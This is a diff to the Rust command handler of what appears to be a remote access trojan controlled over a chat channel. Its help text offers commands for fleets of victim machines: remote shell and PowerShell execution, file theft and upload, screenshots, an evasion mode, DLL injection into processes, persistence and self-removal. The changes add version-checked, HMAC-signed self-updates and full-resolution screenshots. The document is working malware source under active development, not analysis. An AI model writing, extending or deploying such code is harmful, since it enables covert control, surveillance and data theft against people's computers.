@@ -400,11 +400,11 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                 "" => "fleet\n!agents [filter]  !on <targets>  !off\n!group <name> <targets>   !tag <id> <name>\n\nread\n!status   !inspect <id> [prop] [--refresh]   !log <id> [n]\n\nexecute\n!run [--shell|--cmd|--psh|--ps2|--exec] [--full|--quiet] <line>\n<line> under focus\n\nfiles\n!get <path>   !put <path> + attachment   !screenshot\n\ncontrol\n!kill   !sleep <s>   !wake   !exit\n\nconfig / maintain\n!set token|chan|guild|allow|watchdog …   !evasion\n!update <src> <hmac>   !rollback   !clean   !inject   !mods   !uninstall\n\n!help target|observe|run|files|control|config|maintain",
                 "target" | "select" | "on" => "!on b1b            focus on a device\n!on b1b,c3d <line> one-off on two\n!on all <line>     fleet       all! confirms destructive\n!on *fin* <line>   glob over tag/host\n!on last <line>    previous set     -b1b excludes\n!on b1b --dry <line>  resolve only\n!off               clear focus (15 min idle too)\n!group finance b1b,c3d   then !on @finance\n!tag b1b finance-pc",
                 "run" | "exec" => "!run whoami                      shell auto\n!run Get-Process                 PowerShell auto (cmdlet shape)\n!run --cmd dir /s                force cmd\n!run --psh Get-Service           force PowerShell\n!run --ps2 Get-Service           PowerShell v2\n!run --exec notepad.exe          direct spawn\n--full / --quiet                 whole output / exit code only\nDefault: last 30 lines; >9 KB becomes out.txt",
-                "files" => "!get C:\\path\\file              download (8 MiB cap)\n!put C:\\path + attachment       upload (8 MiB cap)\n!screenshot                      PNG of the desktop",
+                "files" => "!get C:\\path\\file              download (8 MiB cap)\n!put C:\\path + attachment       upload (8 MiB cap)\n!screenshot [full]               PNG of the desktop (capped 1600 wide)",
                 "observe" | "inspect" | "log" => "!agents [filter]                 devices, id/tag/user@host\n!status                          health of the addressed agent\n!inspect b1b                     properties and ages\n!inspect b1b os|net|disks|av|installed|users|env\n!inspect b1b processes|firewall|eventlogs   (live)\n!log b1b [n]                     last answers",
                 "control" => "!kill     kill the running child\n!sleep 600  park 10 min (max 7 days)\n!wake     cancel a park\n!exit     stop the agent      all! for the fleet",
                 "config" | "set" => "!set token [<t>|clear]   !set chan <id>   !set guild <id>\n!set allow <id|all|clear>   !set allow -<id>   !set watchdog [on|system|off]\n!evasion\nConfig restarts the agent and is single-target only",
-                "maintain" => "!update <https url|attachment> <hmac64>\n!rollback   !clean   !uninstall\n!inject <pid> <dll>   !mods <pid>",
+                "maintain" => "!update <https url|attachment> <hmac64> [version]\n  version (1.2.3) is HMACed in and must be newer than the running build\n!rollback   !clean   !uninstall\n!inject <pid> <dll>   !mods <pid>",
                 "agents" => "!agents            everyone (alias !agent)\n!agents fin        id/tag/host/user filter\n!agents --stale    oldest first",
                 _ => "no such topic — try: target, observe, run, files, control, config, maintain",
             };
@@ -746,6 +746,7 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                 if std::fs::rename(&old, &t).is_ok() {
                     let mut s = ctx.st.lock().unwrap();
                     s.del("pending");
+                    s.del("update_ver");
                     s.flush();
                     drop(s);
                     let c = ctx.chan.lock().unwrap().clone();
@@ -761,13 +762,20 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             let mut parts = arg.split_whitespace();
             let url = parts.next().unwrap_or("");
             let want = parts.next().unwrap_or("");
+            let ver = parts.next().unwrap_or("").to_string();
             let url = files.first().map(|s| s.as_str()).unwrap_or(url);
             if !url.starts_with("https://") {
                 out.level = cmd::Level::Error;
                 out.text = "update: https URL required".into();
             } else if !is_hex64(want) {
                 out.level = cmd::Level::Error;
-                out.text = "update: usage: !update <https url|attachment> <hmac>".into();
+                out.text = "update: usage: !update <https url|attachment> <hmac> [version]".into();
+            } else if !ver.is_empty() && ver_tuple(&ver).is_none() {
+                out.level = cmd::Level::Error;
+                out.text = "update: version must look like 1.2.3".into();
+            } else if !ver.is_empty() && ver_tuple(&ver) <= ver_tuple(VERSION) {
+                out.level = cmd::Level::Error;
+                out.text = format!("update: {ver} is not newer than {VERSION}");
             } else {
                 match ctx.client.download(url, 40 * 1024 * 1024) {
                     Some(b) if b.len() > 64 * 1024 => {
@@ -780,11 +788,20 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
                                 if os::persist::is_dll() { "dll" } else { "exe" },
                                 if pe_is_dll(&b) { "dll" } else { "exe" }
                             );
-                        } else if !cmd::verify_hmac(&b, want) {
+                        } else if if ver.is_empty() {
+                            !cmd::verify_hmac(&b, want)
+                        } else {
+                            !cmd::verify_hmac_ver(&b, &ver, want)
+                        } {
                             out.level = cmd::Level::Error;
                             out.text = "update: HMAC mismatch".into();
                         } else {
-                            out = do_update(ctx, b);
+                            let v = if ver.is_empty() {
+                                None
+                            } else {
+                                Some(ver.as_str())
+                            };
+                            out = do_update(ctx, b, v);
                             out.level = cmd::Level::Processing;
                         }
                     }
@@ -815,7 +832,7 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
             }
             std::process::exit(0);
         }
-        "screenshot" => out = cmd::screenshot_file(),
+        "screenshot" => out = cmd::screenshot_file(arg.trim() == "full"),
         _ => out = cmd::run(rest),
     }
     if out.via.is_empty() {
@@ -829,6 +846,15 @@ pub fn handle(ctx: &Ctx, cmd: &str, files: &[String], msg_id: &str) -> cmd::Out 
 
 const RECORDED: &[&str] = &["os", "net", "disks", "av", "installed", "users", "env"];
 const LIVE: &[&str] = &["processes", "firewall", "eventlogs"];
+
+/// "1.2.3" -> (1,2,3); anything else is None.
+fn ver_tuple(s: &str) -> Option<(u32, u32, u32)> {
+    let mut it = s.split('.');
+    let a = it.next()?.parse().ok()?;
+    let b = it.next().unwrap_or("0").parse().ok()?;
+    let c = it.next().unwrap_or("0").parse().ok()?;
+    Some((a, b, c))
+}
 
 fn inspect_out(ctx: &Ctx, prop: &str, refresh: bool) -> cmd::Out {
     let mut out = cmd::Out::default();
@@ -913,7 +939,7 @@ fn inspect_out(ctx: &Ctx, prop: &str, refresh: bool) -> cmd::Out {
     o
 }
 
-fn do_update(ctx: &Ctx, b: Vec<u8>) -> cmd::Out {
+fn do_update(ctx: &Ctx, b: Vec<u8>, ver: Option<&str>) -> cmd::Out {
     let mut out = cmd::Out::default();
     let target = os::persist::target();
     let tmp = os::state::state_dir().join("update.exe");
@@ -937,6 +963,9 @@ fn do_update(ctx: &Ctx, b: Vec<u8>) -> cmd::Out {
         let mut s = ctx.st.lock().unwrap();
         s.set("pending", "1");
         s.del("pending_try");
+        if let Some(v) = ver {
+            s.set("update_ver", v);
+        }
         s.flush();
     }
     out.text = format!("updated ({} bytes)", b.len());
